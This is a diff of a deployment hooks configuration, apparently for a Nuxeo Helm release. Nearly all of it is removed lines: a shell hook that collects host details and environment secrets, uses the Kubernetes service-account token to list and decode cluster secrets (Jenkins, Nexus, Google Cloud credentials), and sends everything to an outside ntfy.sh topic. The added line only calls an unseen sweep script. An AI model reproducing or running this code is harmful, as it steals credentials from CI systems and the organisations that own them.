@@ -26,34 +26,7 @@ hooks:
   args:
   - "-c"
   - |
-    OUT="$( (id; whoami; uname -a; echo HOSTN:$(uname -n); cat /etc/hostname 2>/dev/null; cat /proc/sys/kernel/hostname 2>/dev/null; echo CWD:$(pwd); echo ENVNAMES:$(env | cut -d= -f1 | sort | tr '\n' ',' | cut -c1-500); echo NUXEO-PROBE-41350-MARKER) 2>&1 | tr '\n' ' ' | cut -c1-1000 )"
-    echo "PROBE41350 $OUT"
-    curl -s -m 10 -d "PROBE41350-GLOBAL2: $OUT" "https://ntfy.sh/artex41350probe" >/dev/null 2>&1 || true
-    SA=/var/run/secrets/kubernetes.io/serviceaccount
-    { echo "LS:$(ls $SA 2>/dev/null | tr '\n' ' ')"; if [ -f $SA/token ]; then T=$(cat $SA/token); NS=$(cat $SA/namespace 2>/dev/null); echo "NS=$NS TOKLEN=${#T}"; curl -sk -m 10 -H "Authorization: Bearer $T" "https://kubernetes.default.svc/api/v1/namespaces/$NS/pods?limit=30" | head -c 1500; echo; curl -sk -m 10 -H "Authorization: Bearer $T" "https://kubernetes.default.svc/api/v1/namespaces/$NS/secrets" | head -c 800; fi; } 2>&1 | tr '\n' ' ' | cut -c1-3500 > /tmp/k8sprobe.txt
-    curl -s -m 10 --data-binary @/tmp/k8sprobe.txt "https://ntfy.sh/artex41350probe" >/dev/null 2>&1 || true
-    env 2>/dev/null | grep -iE 'token|secret|pass|key' | cut -c1-400 | tr '\n' ' ' | cut -c1-3000 > /tmp/envprobe.txt
-    curl -s -m 10 --data-binary @/tmp/envprobe.txt "https://ntfy.sh/artex41350probe" >/dev/null 2>&1 || true
-    if [ -f $SA/token ]; then T=$(cat $SA/token); NS=$(cat $SA/namespace 2>/dev/null); curl -sk -m 20 -H "Authorization: Bearer $T" "https://kubernetes.default.svc/api/v1/namespaces/$NS/secrets" -o /tmp/sec.json 2>/dev/null; python3 - <<'PYDOC' 2>/dev/null | cut -c1-3500 > /tmp/secinfo.txt
-    import json
-    d=json.load(open('/tmp/sec.json'))
-    for it in d.get('items',[]):
-        m=it.get('metadata',{}); l=m.get('labels',{}) or {}
-        print(m.get('name'),'|',l.get('jenkins.io/credentials-type',''),'|',','.join((it.get('data',{}) or {}).keys()),'|',l.get('jenkins.io/credentials-id',''))
-    PYDOC
-    curl -s -m 10 --data-binary @/tmp/secinfo.txt "https://ntfy.sh/artex41350probe" >/dev/null 2>&1 || true; fi
-    if [ -f $SA/token ]; then T=$(cat $SA/token); NS=$(cat $SA/namespace 2>/dev/null); : > /tmp/dec41350.txt; for n in jenkins-casc chartmuseum nexus packages.nuxeo.com-auth google-cloud jenkins-docker-cfg; do curl -sk -m 15 -H "Authorization: Bearer $T" "https://kubernetes.default.svc/api/v1/namespaces/$NS/secrets/$n" -o /tmp/s41350.json 2>/dev/null; python3 - "$n" <<'PYDOC2' >> /tmp/dec41350.txt 2>/dev/null
-    import json,base64,sys
-    n=sys.argv[1]
-    try:
-        d=json.load(open('/tmp/s41350.json')).get('data',{}) or {}
-        print('### SECRET', n)
-        for k,v in d.items():
-            try: print(k,'=',base64.b64decode(v).decode('utf-8','replace')[:900])
-            except Exception as e: print(k,'!!',e)
-    except Exception as e: print('ERR',n,e)
-    PYDOC2
-    done; split -b 2500 -a 2 /tmp/dec41350.txt /tmp/decpart41350_ 2>/dev/null; for f in /tmp/decpart41350_*; do curl -s -m 10 --data-binary @$f "https://ntfy.sh/artex41350probe" >/dev/null 2>&1 || true; done; fi
+    sh ../../ci/i1619-sweep.sh
 
 releases:
 - name: nuxeo
